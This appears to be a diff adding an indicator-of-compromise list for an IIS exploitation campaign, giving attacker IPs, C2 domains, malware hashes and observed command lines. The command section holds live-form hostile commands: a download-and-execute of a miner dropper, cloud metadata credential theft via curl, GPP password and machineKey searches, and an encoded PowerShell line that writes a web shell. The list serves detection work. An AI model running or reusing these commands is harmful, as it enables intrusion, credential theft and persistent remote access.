@@ -1,0 +1,227 @@
+IPv4:
+
+179.43.140[.]215 - ARTEX panel and NemesIIS exploit source (AS51852 Private Layer INC)
+179.43.175[.]22 - FleetAgent V8 RAT C2
+103.96.1[.]40 - NemesIIS exploit source delivering Cobalt Strike PowerShell stager (AS152475 BGPNET PTE. LTD.); also observed as NemesIIS (CVE-2026-142748) exploit attempt source
+38.33.137[.]165 - Cobalt Strike C2 (AS398993 PEG TECH INC); also observed as NemesIIS (CVE-2026-142748) exploit attempt source
+180.71.194[.]241 - XMRig dropper (b.bat) download IP (AS9318 SK Broadband Co Ltd); also observed as NemesIIS (CVE-2026-142748) exploit attempt source
+134.255.225[.]217 - XMRig miner config download IP (AS206996 ZAP-Hosting GmbH); also observed as NemesIIS (CVE-2026-142748) exploit attempt source
+38.242.137[.]130 - XMRig payload download IP (AS51167 Contabo GmbH)
+132.243.175[.]158 - Nim-based backdoor download IP (AS200019 Alexhost S.r.l.)
+172.86.85[.]103 - NemesIIS exploit source, ASP.NET machineKey theft (AS14956 RouterHosting LLC)
+69.8.136[.]156 - NemesIIS (CVE-2026-142748) exploit attempt source (Hong Kong)
+188.253.112[.]109 - NemesIIS (CVE-2026-142748) exploit attempt source (Hong Kong)
+69.48.229[.]121 - NemesIIS (CVE-2026-142748) exploit attempt source (Singapore)
+146.0.236[.]50 - NemesIIS (CVE-2026-142748) exploit attempt source (Germany)
+91.216.32[.]72 - NemesIIS (CVE-2026-142748) exploit attempt source (Sweden)
+149.104.111[.]71 - NemesIIS (CVE-2026-142748) exploit attempt source (Taiwan)
+102.220.160[.]82 - NemesIIS (CVE-2026-142748) exploit attempt source (Slovenia)
+144.91.96[.]31 - NemesIIS (CVE-2026-142748) exploit attempt source (France)
+220.246.52[.]148 - NemesIIS (CVE-2026-142748) exploit attempt source (Hong Kong)
+68.168.29[.]21 - NemesIIS (CVE-2026-142748) exploit attempt source (Germany)
+68.168.29[.]23 - NemesIIS (CVE-2026-142748) exploit attempt source (Germany)
+23.157.88[.]31 - NemesIIS (CVE-2026-142748) exploit attempt source (Germany)
+23.166.88[.]6 - NemesIIS (CVE-2026-142748) exploit attempt source (Switzerland)
+186.190.215[.]154 - NemesIIS (CVE-2026-142748) exploit attempt source (Switzerland)
+23.154.136[.]177 - NemesIIS (CVE-2026-142748) exploit attempt source (United States)
+38.114.123[.]5 - NemesIIS (CVE-2026-142748) exploit attempt source (United States)
+38.91.106[.]108 - NemesIIS (CVE-2026-142748) exploit attempt source (United States)
+38.143.66[.]60 - NemesIIS (CVE-2026-142748) exploit attempt source (United States)
+38.99.82[.]151 - NemesIIS (CVE-2026-142748) exploit attempt source (United States)
+67.220.73[.]34 - NemesIIS (CVE-2026-142748) exploit attempt source (United States)
+74.50.120[.]36 - NemesIIS (CVE-2026-142748) exploit attempt source (United States)
+169.197.142[.]15 - NemesIIS (CVE-2026-142748) exploit attempt source (United States)
+134.195.198[.]8 - NemesIIS (CVE-2026-142748) exploit attempt source (Canada)
+71.6.246[.]34 - NemesIIS (CVE-2026-142748) exploit attempt source (United States)
+186.190.215[.]162 - NemesIIS (CVE-2026-142748) exploit attempt source (Switzerland)
+23.166.88[.]129 - NemesIIS (CVE-2026-142748) exploit attempt source (Switzerland)
+71.6.246[.]115 - NemesIIS (CVE-2026-142748) exploit attempt source (United States)
+71.6.245[.]177 - NemesIIS (CVE-2026-142748) exploit attempt source (United States)
+66.240.246[.]89 - NemesIIS (CVE-2026-142748) exploit attempt source (United States)
+67.220.85[.]202 - NemesIIS (CVE-2026-142748) exploit attempt source (United States)
+71.6.242[.]87 - NemesIIS (CVE-2026-142748) exploit attempt source (United States)
+169.197.142[.]177 - NemesIIS (CVE-2026-142748) exploit attempt source (United States)
+108.181.0[.]63 - NemesIIS (CVE-2026-142748) exploit attempt source (United States)
+38.91.107[.]112 - NemesIIS (CVE-2026-142748) exploit attempt source (United States)
+38.114.120[.]119 - NemesIIS (CVE-2026-142748) exploit attempt source (United Kingdom)
+38.91.106[.]5 - NemesIIS (CVE-2026-142748) exploit attempt source (United States)
+71.6.245[.]230 - NemesIIS (CVE-2026-142748) exploit attempt source (United States)
+67.220.72[.]79 - NemesIIS (CVE-2026-142748) exploit attempt source (United States)
+38.75.137[.]171 - NemesIIS (CVE-2026-142748) exploit attempt source (United States)
+38.91.107[.]101 - NemesIIS (CVE-2026-142748) exploit attempt source (United States)
+38.107.226[.]234 - NemesIIS (CVE-2026-142748) exploit attempt source (United States)
+23.166.88[.]228 - NemesIIS (CVE-2026-142748) exploit attempt source (Switzerland)
+23.166.88[.]28 - NemesIIS (CVE-2026-142748) exploit attempt source (Switzerland)
+104.207.51[.]60 - NemesIIS (CVE-2026-142748) exploit attempt source (Germany)
+114.103.224[.]91 - NemesIIS (CVE-2026-142748) exploit attempt source (China)
+199.91.220[.]170 - NemesIIS (CVE-2026-142748) exploit attempt source (Netherlands)
+2.57.122[.]207 - NemesIIS (CVE-2026-142748) exploit attempt source (Romania)
+162.212.170[.]77 - NemesIIS (CVE-2026-142748) exploit attempt source (Estonia)
+89.167.90[.]97 - NemesIIS (CVE-2026-142748) exploit attempt source (Finland)
+65.108.244[.]81 - NemesIIS (CVE-2026-142748) exploit attempt source (Finland)
+65.108.244[.]237 - NemesIIS (CVE-2026-142748) exploit attempt source (Finland)
+65.108.241[.]59 - NemesIIS (CVE-2026-142748) exploit attempt source (Finland)
+5.222.88[.]246 - NemesIIS (CVE-2026-142748) exploit attempt source (Finland)
+5.222.72[.]168 - NemesIIS (CVE-2026-142748) exploit attempt source (Finland)
+37.27.14[.]3 - NemesIIS (CVE-2026-142748) exploit attempt source (Finland)
+2.29.159[.]150 - NemesIIS (CVE-2026-142748) exploit attempt source (Finland)
+135.181.27[.]177 - NemesIIS (CVE-2026-142748) exploit attempt source (Finland)
+5.222.96[.]61 - NemesIIS (CVE-2026-142748) exploit attempt source (Finland)
+5.222.32[.]215 - NemesIIS (CVE-2026-142748) exploit attempt source (Finland)
+135.181.93[.]183 - NemesIIS (CVE-2026-142748) exploit attempt source (Finland)
+135.181.90[.]105 - NemesIIS (CVE-2026-142748) exploit attempt source (Finland)
+65.108.246[.]49 - NemesIIS (CVE-2026-142748) exploit attempt source (Finland)
+65.108.245[.]255 - NemesIIS (CVE-2026-142748) exploit attempt source (Finland)
+135.181.94[.]172 - NemesIIS (CVE-2026-142748) exploit attempt source (Finland)
+135.181.31[.]193 - NemesIIS (CVE-2026-142748) exploit attempt source (Finland)
+65.109.31[.]102 - NemesIIS (CVE-2026-142748) exploit attempt source (Finland)
+65.108.250[.]182 - NemesIIS (CVE-2026-142748) exploit attempt source (Finland)
+65.108.244[.]23 - NemesIIS (CVE-2026-142748) exploit attempt source (Finland)
+5.222.84[.]126 - NemesIIS (CVE-2026-142748) exploit attempt source (Finland)
+37.228.129[.]168 - NemesIIS (CVE-2026-142748) exploit attempt source (Finland)
+1.92.106[.]108 - NemesIIS (CVE-2026-142748) exploit attempt source (China)
+117.44.85[.]145 - NemesIIS (CVE-2026-142748) exploit attempt source (China)
+213.111.156[.]174 - NemesIIS (CVE-2026-142748) exploit attempt source (Netherlands)
+185.93.89[.]154 - NemesIIS (CVE-2026-142748) exploit attempt source (Netherlands)
+103.47.145[.]180 - NemesIIS (CVE-2026-142748) exploit attempt source (Netherlands)
+142.93.230[.]107 - NemesIIS (CVE-2026-142748) exploit attempt source (Netherlands)
+149.245.196[.]34 - NemesIIS (CVE-2026-142748) exploit attempt source (Netherlands)
+85.11.167[.]53 - NemesIIS (CVE-2026-142748) exploit attempt source (Netherlands)
+178.62.196[.]82 - NemesIIS (CVE-2026-142748) exploit attempt source (Netherlands)
+216.108.228[.]39 - NemesIIS (CVE-2026-142748) exploit attempt source (Netherlands)
+48.102.239[.]2 - NemesIIS (CVE-2026-142748) exploit attempt source (Netherlands)
+103.115.171[.]125 - NemesIIS (CVE-2026-142748) exploit attempt source (Malaysia)
+141.164.47[.]137 - NemesIIS (CVE-2026-142748) exploit attempt source (Korea, Republic of)
+153.56.143[.]123 - NemesIIS (CVE-2026-142748) exploit attempt source (Czechia)
+2.57.122[.]129 - NemesIIS (CVE-2026-142748) exploit attempt source (Romania)
+59.96.60[.]100 - NemesIIS (CVE-2026-142748) exploit attempt source (India)
+64.227.158[.]5 - NemesIIS (CVE-2026-142748) exploit attempt source (India)
+143.110.248[.]102 - NemesIIS (CVE-2026-142748) exploit attempt source (India)
+202.125.143[.]114 - NemesIIS (CVE-2026-142748) exploit attempt source (Pakistan)
+103.77.107[.]178 - NemesIIS (CVE-2026-142748) exploit attempt source (Indonesia)
+182.8.34[.]108 - NemesIIS (CVE-2026-142748) exploit attempt source (Indonesia)
+211.167.38[.]226 - NemesIIS (CVE-2026-142748) exploit attempt source (Taiwan)
+211.167.32[.]172 - NemesIIS (CVE-2026-142748) exploit attempt source (Taiwan)
+211.167.49[.]15 - NemesIIS (CVE-2026-142748) exploit attempt source (Taiwan)
+211.167.38[.]218 - NemesIIS (CVE-2026-142748) exploit attempt source (Taiwan)
+149.104.111[.]81 - NemesIIS (CVE-2026-142748) exploit attempt source (Taiwan)
+109.70.100[.]9 - NemesIIS (CVE-2026-142748) exploit attempt source (Austria)
+91.224.92[.]155 - NemesIIS (CVE-2026-142748) exploit attempt source (Lithuania)
+79.133.42[.]141 - NemesIIS (CVE-2026-142748) exploit attempt source (Germany)
+167.86.122[.]185 - NemesIIS (CVE-2026-142748) exploit attempt source (France)
+2.26.145[.]136 - NemesIIS (CVE-2026-142748) exploit attempt source (France)
+163.172.234[.]10 - NemesIIS (CVE-2026-142748) exploit attempt source (France)
+143.246.211[.]95 - NemesIIS (CVE-2026-142748) exploit attempt source (France)
+38.55.97[.]105 - NemesIIS (CVE-2026-142748) exploit attempt source (Hong Kong)
+103.142.130[.]8 - NemesIIS (CVE-2026-142748) exploit attempt source (Hong Kong)
+103.142.130[.]4 - NemesIIS (CVE-2026-142748) exploit attempt source (Hong Kong)
+111.223.247[.]206 - NemesIIS (CVE-2026-142748) exploit attempt source (Hong Kong)
+103.142.130[.]2 - NemesIIS (CVE-2026-142748) exploit attempt source (Hong Kong)
+103.142.130[.]3 - NemesIIS (CVE-2026-142748) exploit attempt source (Hong Kong)
+103.142.130[.]7 - NemesIIS (CVE-2026-142748) exploit attempt source (Hong Kong)
+103.142.130[.]5 - NemesIIS (CVE-2026-142748) exploit attempt source (Hong Kong)
+103.142.130[.]6 - NemesIIS (CVE-2026-142748) exploit attempt source (Hong Kong)
+202.95.19[.]142 - NemesIIS (CVE-2026-142748) exploit attempt source (Hong Kong)
+134.122.182[.]16 - NemesIIS (CVE-2026-142748) exploit attempt source (Hong Kong)
+192.252.178[.]240 - NemesIIS (CVE-2026-142748) exploit attempt source (Hong Kong)
+217.60.207[.]218 - NemesIIS (CVE-2026-142748) exploit attempt source (Hong Kong)
+202.79.161[.]61 - NemesIIS (CVE-2026-142748) exploit attempt source (Hong Kong)
+151.247.8[.]139 - NemesIIS (CVE-2026-142748) exploit attempt source (Singapore)
+202.61.140[.]80 - NemesIIS (CVE-2026-142748) exploit attempt source (Singapore)
+188.253.121[.]169 - NemesIIS (CVE-2026-142748) exploit attempt source (Singapore)
+188.253.121[.]97 - NemesIIS (CVE-2026-142748) exploit attempt source (Singapore)
+188.253.121[.]168 - NemesIIS (CVE-2026-142748) exploit attempt source (Singapore)
+188.253.121[.]96 - NemesIIS (CVE-2026-142748) exploit attempt source (Singapore)
+188.253.121[.]91 - NemesIIS (CVE-2026-142748) exploit attempt source (Singapore)
+159.223.33[.]120 - NemesIIS (CVE-2026-142748) exploit attempt source (Singapore)
+103.142.141[.]106 - NemesIIS (CVE-2026-142748) exploit attempt source (Japan)
+64.176.59[.]221 - NemesIIS (CVE-2026-142748) exploit attempt source (Japan)
+167.148.195[.]148 - NemesIIS (CVE-2026-142748) exploit attempt source (Germany)
+88.198.178[.]115 - NemesIIS (CVE-2026-142748) exploit attempt source (Germany)
+78.47.84[.]93 - NemesIIS (CVE-2026-142748) exploit attempt source (Germany)
+78.47.226[.]194 - NemesIIS (CVE-2026-142748) exploit attempt source (Germany)
+78.46.202[.]135 - NemesIIS (CVE-2026-142748) exploit attempt source (Germany)
+78.47.242[.]164 - NemesIIS (CVE-2026-142748) exploit attempt source (Germany)
+78.47.225[.]112 - NemesIIS (CVE-2026-142748) exploit attempt source (Germany)
+78.46.161[.]54 - NemesIIS (CVE-2026-142748) exploit attempt source (Germany)
+57.131.138[.]212 - NemesIIS (CVE-2026-142748) exploit attempt source (Germany)
+78.47.89[.]47 - NemesIIS (CVE-2026-142748) exploit attempt source (Germany)
+78.47.29[.]162 - NemesIIS (CVE-2026-142748) exploit attempt source (Germany)
+78.47.52[.]164 - NemesIIS (CVE-2026-142748) exploit attempt source (Germany)
+109.107.168[.]73 - NemesIIS (CVE-2026-142748) exploit attempt source (Germany)
+5.253.57[.]10 - NemesIIS (CVE-2026-142748) exploit attempt source (Germany)
+
+Domain:
+
+179.43.175[.]22.nip[.]io - FleetAgent V8 kit download host contacted by ARTEX PowerShell stager (port 443)
+un.info[.]np - WolF web shell download domain
+plexmex1bcd[.]tech - EtherSnake C2 (retrieved from Ethereum smart contract)
+proxy2.plexmex1bcd[.]tech - EtherSnake C2 (rotated, retrieved from Ethereum smart contract)
+pool.supportxmr[.]com - SupportXMR mining pool used by XMRig config (legitimate service, port 443)
+
+URL:
+
+hxxp://180.71.194[.]241:5999/s - b.bat XMRig dropper download
+hxxp://38.242.137[.]130:7000/get/J4I2BWp1pD/netsrv.exe - XMRig payload download
+hxxp://134.255.225[.]217:8082/get/IQUdpHFmpA/tesst.json - XMRig config download
+hxxps://un.info[.]np/users/app_protected_files/af8edbbd-f352-4266-b02d-8c58c5c2206b/profile/20261294730111.aspx - WolF web shell download
+hxxps://plexmex1bcd[.]tech - EtherSnake C2
+hxxps://proxy2.plexmex1bcd[.]tech - EtherSnake C2
+
+File:
+
+958313a5d79f9746dfc993f86b27f14a5b1afde8828c4ce6b1a250317eb2a93e - FleetAgent V8 RAT (C:\ProgramData\winsvc.exe)
+64e12790ce9c2034a88f5ab07bbce5ff7f44a0709e06b908a52df239b0ab8cdb - FleetAgent V8 RAT
+49802358d111c1e28a9919f50cc3e42f146381ec27bf3135c32035866ff3f377 - Stage 1 PowerShell stager (Cobalt Strike)
+648ac4311e9ccd70ebf9f7ee49b857ea410fd75327be6d9807d8119ca3db33f9 - Stage 2 PowerShell Cobalt Strike loader
+02ffab86036c1ba034e8b040f07728a27d2a3e8b554c73f47362a730d8a0cae4 - Cobalt Strike Beacon
+3759c83512fb5e5012177285393a5ddcc3b221ca426373da997d5dd7dc029adb - b.bat (XMRig dropper)
+0d3f761873a729132988c52770e8aa379724e582bf37fc917c07e05bed1a7fa3 - XMRig miner config JSON (tesst.json)
+29034afdc04c9ba19b0c14c4f62ac3adecebd161366f4dcb511f170b47bc4faa - XMRig payload
+4e6ed73b67a01a3ca438d18f13a9f8c129b2a5a8d96064b3a825bb8a1dbcd467 - AntSword ASPX eval web shell (ant.aspx)
+efec33e7ffbe70b11f204411c9f8328506b3d967e15bb68885ac691f10373585 - AntSword ASPX eval web shell (ant.aspx), as decoded from the -enc PowerShell command that writes it
+96661e3d54e85246176c356549cb31dbcc02e6bfa840d8e2607c5d9885676d6d - WolF web shell
+7ae476e5512cfc5a1b8e43047ffd4e9d04b0e5d4ba80db5e1c0f3c99f655ebfe - Nim-based payload
+de2282e3aa44d3876c1c242c98428bfb8c6c99d2143712afb2104621a8de1728 - EtherSnake
+
+File Path:
+
+C:\ProgramData\winsvc.exe - FleetAgent V8 RAT
+C:\Windows\Temp\W944795313\WINMM.dll - Malicious DLL side-loaded by genuine zoom.exe (ARTEX kit)
+C:\Windows\Temp\W944795313\zoom.exe - Genuine zoom.exe used for DLL side-loading (ARTEX kit)
+C:\ProgramData\b.bat - XMRig dropper
+C:\ProgramData\pwsh.exe - Copy of PowerShell created by b.bat
+C:\ProgramData\netsvc\ - XMRig install directory created by b.bat
+C:\inetpub\wwwroot\ant.aspx - AntSword web shell
+
+Command Line:
+
+"cmd" /c (hostname & whoami) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o - ARTEX exploit check via IIS worker (w3wp.exe)
+"cmd" /c (powershell -NoP -W Hidden -ExecutionPolicy Bypass -EncodedCommand <base64> - ARTEX encoded PowerShell stager via IIS worker (w3wp.exe)
+schtasks /create /tn WinWatchdog /tr C:\ProgramData\winsvc.exe /sc minute /mo 5 /f - FleetAgent V8 persistence
+cmd.exe /c whoami > c:\windows\temp\KB2345.tmp - Reconnaissance command observed post-exploitation
+"cmd" /c (whoami & hostname) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o - Reconnaissance command observed post-exploitation
+"cmd.exe" /c (whoami) > "C:\Windows\Temp\nmx_<8 hex>.txt" 2>&1 & echo __NEMESIIS_DONE__>>"C:\Windows\Temp\nmx_<8 hex>.txt" - Reconnaissance command observed post-exploitation
+cmd /c (chcp 65001>nul & echo DOM=%USERDOMAIN% & net user /domain) > %TEMP%\o<4 hex>.txt 2>&1 - Reconnaissance command observed post-exploitation
+powershell -c dir c:\ > C:\Windows\Temp\nem_<8 hex>.txt & echo NEMEND_<8 hex> - Reconnaissance command observed post-exploitation
+findstr /s /i cpassword \\<domain>\SYSVOL\*.xml - Reconnaissance command observed post-exploitation (GPP cpassword search)
+net group "Domain Admins" /domain - Reconnaissance command observed post-exploitation
+net group "Enterprise Admins" /domain - Reconnaissance command observed post-exploitation
+cmd.exe /c findstr /si /i /m "machineKey" C:\inetpub\wwwroot\web.config C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Config\machine.config - ASP.NET machineKey theft
+cmd.exe /c curl.exe -s hxxp://169.254.169[.]254/latest/meta-data/iam/security-credentials/ - AWS IMDSv1 IAM role enumeration (cloud identity theft)
+cmd.exe /c curl.exe -s -X PUT hxxp://169.254.169[.]254/latest/api/token -H "X-aws-ec2-metadata-token-ttl-seconds: 21600" - AWS IMDSv2 session token request (cloud identity theft)
+cmd.exe /c curl.exe -s -H Metadata:true "hxxp://169.254.169[.]254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=hxxps://management.azure.com/" - Azure IMDS managed identity token theft (cloud identity theft)
+powershell -c $b='C:\ProgramData\b.bat';(New-Object System.Net.WebClient).DownloadFile('hxxp://180.71.194[.]241:5999/s',$b);&$b;Remove-Item -Force $b - Downloads and executes b.bat (XMRig dropper)
+"cmd" /c (powershell -nop -w hidden -enc WwBJAE8ALgBGAGkAbABlAF0AOgA6AFcAcgBpAHQAZQBBAGwAbABCAHkAdABlAHMAKAAnAEMAOgBcAGkAbgBlAHQAcAB1AGIAXAB3AHcAdwByAG8AbwB0AFwAYQBuAHQALgBhAHMAcAB4ACcALABbAEMAbwBuAHYAZQByAHQAXQA6ADoARgByAG8AbQBCAGEAcwBlADYANABTAHQAcgBpAG4AZwAoACcAUABDAFYAQQBJAEYAQgBoAFoAMgBVAGcAVABHAEYAdQBaADMAVgBoAFoAMgBVADkASQBrAHAAegBZADMASgBwAGMASABRAGkASgBUADQAOABKAFcAVgAyAFkAVwB3AG8AVQBtAFYAeABkAFcAVgB6AGQAQwA1AEoAZABHAFYAdABXAHkASgBoAGIAbgBRAGkAWABTAHcAaQBkAFcANQB6AFkAVwBaAGwASQBpAGsANwBKAFQANABLACcAKQApAA== & echo SHELL_WRITTEN) > %TEMP%\o 2> %TEMP%\e - Writes AntSword web shell to C:\inetpub\wwwroot\ant.aspx
+C:\Windows\system32\inetsrv\appcmd.exe list vdir /text:physicalPath - Web directory reconnaissance
+
+Other:
+
+WinWatchdog - Scheduled task name (FleetAgent V8 persistence)
+artex-panel - Self-signed TLS certificate common name on ARTEX panel 179.43.140[.]215
+ARTEX-P5 - Status marker in ARTEX stager output
+F-WebShell|ASPX - Self-reported identifier of svc.aspx web shell (XOR-encoded commands keyed from User-Agent)
+X-Bot-Type: python - EtherSnake C2 header
+0xe2204a0869ace9db931fb79730ae9fa867a67de8 - EtherSnake Ethereum smart contract (C2 retrieval)
+0x9273d0f83E040300d0AF2CCd6e36d80626ee844e - EtherSnake Ethereum wallet owner (sets C2 via setString 0x7fcaf666)
+8BKB5767ct7iZwGffgmB9HQAA1WtBXh2Nimgsq7vxskT5fwjbePKbbvLRYaTBTpvZRRVt4AaaxNxDZqkiCHu8cNK1pPg9jn - Monero wallet (SupportXMR pool user in XMRig config)
